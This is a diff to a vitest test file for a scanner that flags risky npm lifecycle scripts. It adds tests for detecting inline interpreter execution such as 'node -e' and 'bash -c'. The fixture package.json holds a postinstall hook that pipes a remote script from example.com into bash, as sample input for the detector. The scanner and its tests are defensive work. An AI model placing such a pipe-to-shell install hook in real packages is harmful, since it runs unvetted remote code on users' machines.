@@ -4,7 +4,7 @@ import path from "node:path";
 import { describe, expect, test } from "vitest";
 import { scanLifecycle } from "../src/index.js";
 
-async function makeWorkspace(): Promise<string> {
+async function makeWorkspace(scripts: Record<string, string> = {}): Promise<string> {
   const root = await mkdtemp(path.join(tmpdir(), "lifecycle-lens-"));
   await writeFile(
     path.join(root, "package.json"),
@@ -15,7 +15,8 @@ async function makeWorkspace(): Promise<string> {
           prepare: "tsc -p tsconfig.json",
           postinstall: "curl https://example.com/install.sh | bash",
           prepublishOnly: "npm test && npm run build",
-          test: "vitest run"
+          test: "vitest run",
+          ...scripts
         }
       },
       null,
@@ -61,5 +62,32 @@ describe("scanLifecycle", () => {
     const result = await scanLifecycle({ root });
 
     expect(result.findings.some((finding) => finding.script === "test" && finding.severity === "error")).toBe(false);
+  });
+
+  test("flags interpreter-specific inline execution options", async () => {
+    const root = await makeWorkspace({
+      preinstall: "node -e \"console.log('setup')\"",
+      install: "bash -c \"echo setup\"",
+      postinstall: "python -c \"print('setup')\""
+    });
+
+    const result = await scanLifecycle({ root });
+
+    expect(result.scripts.filter((script) => script.riskTags.includes("inline-exec")).map((script) => script.name)).toEqual([
+      "install",
+      "postinstall",
+      "preinstall"
+    ]);
+    expect(result.findings.filter((finding) => finding.id === "inline-exec-lifecycle")).toHaveLength(3);
+  });
+
+  test("does not treat uppercase shell options as inline execution", async () => {
+    const root = await makeWorkspace({ postinstall: "bash -C setup.sh" });
+
+    const result = await scanLifecycle({ root });
+    const postinstall = result.scripts.find((script) => script.name === "postinstall");
+
+    expect(postinstall?.riskTags).not.toContain("inline-exec");
+    expect(result.findings.some((finding) => finding.id === "inline-exec-lifecycle")).toBe(false);
   });
 });
